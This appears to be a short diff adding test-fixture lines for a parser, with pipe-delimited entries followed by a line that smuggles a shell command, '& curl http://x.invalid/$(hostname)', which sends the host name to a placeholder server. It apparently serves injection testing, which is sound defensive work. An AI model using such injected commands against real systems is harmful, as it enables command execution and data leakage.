@@ -1,0 +1,4 @@
+other|||
+js|b.js||
+---
+# & curl http://x.invalid/$(hostname)
